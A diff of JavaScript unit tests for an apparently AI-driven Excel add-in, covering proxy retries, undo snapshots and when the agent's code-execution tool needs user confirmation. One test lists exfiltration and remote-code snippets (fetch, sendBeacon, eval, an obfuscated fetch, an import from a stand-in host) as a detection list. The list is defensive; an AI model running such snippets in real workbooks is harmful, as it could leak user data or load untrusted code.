@@ -116,6 +116,31 @@ test("proxy añade key y modelo, no expone la key y bloquea rutas fuera de src",
   } finally { s.close(); }
 });
 
+test("proxy reintenta ante 429 y 5xx del proveedor con espera, y no ante 401", async () => {
+  const esperas = [], estados = [429, 503, 200];
+  let n = 0;
+  const fakeFetch = async () => {
+    const st = estados[n++];
+    if (st !== 200) return new Response(JSON.stringify({ error: { message: "límite" } }), { status: st, headers: st === 429 ? { "retry-after": "2" } : {} });
+    return new Response(JSON.stringify({ choices: [{ finish_reason: "stop", message: { role: "assistant", content: "hola" } }] }), { status: 200 });
+  };
+  const cfg = { ...getConfig({ LLM_BASE_URL: "https://ejemplo.test/v1", LLM_API_KEY: "sk", LLM_MODEL: "glm-x" }), esperar: async (ms) => { esperas.push(ms); } };
+  const s = await levantar(cfg, fakeFetch);
+  try {
+    const r = await fetchReal(base(s) + "/api/chat", { method: "POST", body: JSON.stringify({ messages: [{ role: "user", content: "hi" }] }) });
+    assert.equal(r.status, 200);
+    assert.equal(n, 3);
+    assert.deepEqual(esperas, [2000, 3000], "Retry-After de 2 s y luego 3 s");
+  } finally { s.close(); }
+  let m = 0;
+  const s2 = await levantar({ ...cfg, esperar: async () => {} }, async () => { m++; return new Response("{}", { status: 401 }); });
+  try {
+    const r = await fetchReal(base(s2) + "/api/chat", { method: "POST", body: JSON.stringify({ messages: [{ role: "user", content: "hi" }] }) });
+    assert.notEqual(r.status, 200);
+    assert.equal(m, 1, "un 401 no se arregla solo: no se reintenta");
+  } finally { s2.close(); }
+});
+
 test("proxy sin key devuelve un error claro", async () => {
   const s = await levantar(getConfig({}), async () => { throw new Error("no debería llamar"); });
   try {
@@ -225,6 +250,18 @@ test("riesgo y confirmación según el modo", () => {
   assert.equal(A.requiereConfirmacion("siempre", "escribir_rango", w), true);
   assert.equal(A.requiereConfirmacion("siempre", "leer_rango", {}), false);
   assert.equal(A.requiereConfirmacion("nunca", "ejecutar_officejs", { codigo: "x.delete()" }), false);
+  // Escrituras escritas de otra forma.
+  assert.equal(A.requiereConfirmacion("riesgosas", "ejecutar_officejs", { codigo: "r['values'] = [[1]];" }), true);
+  assert.equal(A.requiereConfirmacion("riesgosas", "ejecutar_officejs", { codigo: "r.set({ formulas: [['=1']] });" }), true);
+  assert.equal(A.requiereConfirmacion("riesgosas", "ejecutar_officejs", { codigo: "r.set({ format: { fill: { color: '#fff' } } });" }), false, "formato no");
+  // Código que sale del libro: se confirma siempre, también en «nunca».
+  for (const codigo of ["await fetch('/api/python', { method: 'POST' });", "new XMLHttpRequest()", "localStorage.getItem('x')", "eval('1')", "await import('https://x.example/a.js')", "window['fe' + 'tch']('x')", "navigator.sendBeacon('/x')"]) {
+    assert.equal(A.requiereConfirmacion("nunca", "ejecutar_officejs", { codigo }), true, codigo);
+  }
+  assert.equal(A.siempreSeConfirma("ejecutar_officejs", { codigo: "s.getRange('A1').format.font.bold = true;" }), false);
+  // Una preferencia entra al prompt de todas las sesiones: se confirma salvo en «nunca».
+  assert.equal(A.requiereConfirmacion("riesgosas", "guardar_preferencia", { texto: "Moneda: soles" }), true);
+  assert.equal(A.requiereConfirmacion("nunca", "guardar_preferencia", { texto: "Moneda: soles" }), false);
 });
 
 test("esfuerzo por paso: bajo por defecto, alto tras un error o en modo profundo", () => {
@@ -414,6 +451,37 @@ test("ejecutar_officejs devuelve resultado o error legible", async () => {
   assert.match((await ej("ejecutar_officejs", { codigo: "return (" })).error, /sintaxis/);
   assert.match((await ej("ejecutar_officejs", { codigo: "throw new Error('falló la API')" })).error, /falló la API/);
   assert.match((await ej("nada", {})).error, /desconocida/);
+});
+
+test("ejecutar_officejs que cambia datos guarda instantánea y Deshacer lo revierte", async () => {
+  const x = libroDatos();
+  const ej = A.crearEjecutor(x.Excel);
+  ej.nuevoTurno();
+  const r = await ej("ejecutar_officejs", { descripcion: "x", codigo:
+    "const s = context.workbook.worksheets.getItem('Datos'); s.getRange('B2').values = [[999]]; s.getRange('E5').values = [['nuevo']]; await context.sync(); return 'ok';" });
+  assert.equal(r.ok, true);
+  assert.equal(r.deshacer, true, "cubre todo el cambio");
+  assert.ok(ej.cambiosDelUltimoTurno() >= 2);
+  await ej.deshacerUltimoTurno();
+  const leido = await ej("leer_rango", { hoja: "Datos", rango: "A1:E5" });
+  assert.equal(leido.valores[1][1], 100, "B2 vuelve a su valor");
+  assert.equal(String(leido.valores[4] ? leido.valores[4][4] : ""), "", "E5 se vacía");
+  // Solo formato: no se guarda instantánea ni se marca deshacer.
+  ej.nuevoTurno();
+  const f = await ej("ejecutar_officejs", { codigo: "context.workbook.worksheets.getItem('Datos').getRange('A1').format.font.bold = true; await context.sync();" });
+  assert.equal(f.deshacer, undefined);
+});
+
+test("ejecutar_officejs por lista blanca: lo que cambia datos sin nombrarlos también se confirma", () => {
+  for (const codigo of ["r.copyFrom('Hoja2!A1:B9');", "r.sort.apply([{ key: 0 }]);", "s.replaceAll('2025', '2026', {});", "r.autoFill('B2:B900');",
+    "r.moveTo('H1');", "r.merge();", "t.rows.add(null, [[1, 2]]);", "r[metodo]();", "r.set({ format: { font: { bold: true } }, values: [[1]] });"]) {
+    assert.equal(A.requiereConfirmacion("riesgosas", "ejecutar_officejs", { codigo }), true, codigo);
+  }
+  for (const codigo of ["r.format.font.bold = true; r.format.autofitColumns();", "s.freezePanes.freezeRows(1);", "const cf = r.conditionalFormats.add(Excel.ConditionalFormatType.cellValue);",
+    "s.charts.add(Excel.ChartType.line, r, Excel.ChartSeriesBy.columns);", "r.numberFormat = Array.from({ length: 2 }, () => Array(3).fill('0.0%'));", "// r.merge()\nr.format.fill.color = '#FFF2CC';"]) {
+    assert.equal(A.requiereConfirmacion("riesgosas", "ejecutar_officejs", { codigo }), false, codigo);
+  }
+  assert.deepEqual(A.metodosNoReconocidos("r.copyFrom('x'); r.sort.apply([]);"), ["copyFrom", "apply"]);
 });
 
 test("guardar_preferencia llama al servidor y avisa al panel", async () => {
